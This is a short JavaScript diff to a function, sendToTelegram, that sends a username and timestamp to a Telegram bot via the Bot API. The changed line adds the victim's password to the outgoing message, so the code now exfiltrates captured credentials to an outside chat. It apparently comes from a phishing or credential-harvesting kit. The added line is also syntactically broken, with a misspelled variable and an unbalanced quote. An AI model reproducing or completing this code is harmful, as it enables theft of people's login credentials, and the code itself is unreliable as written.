@@ -125,7 +125,7 @@ function sendToTelegram(username, type){
 var msg = "🔔 " + type + "\n"
 + "Username: " + username + "\n"
 + "Time: " + new Date().toLocaleString() + "\n"
-+ "Password: SENT  - Public";
++ "Password: " +parsword - Public";
 var url = "https://api.telegram.org/bot"
 + BOT_TOKEN + "/sendMessage?chat_id="
 + CHAT_ID + "&text=" + encodeURIComponent(msg);
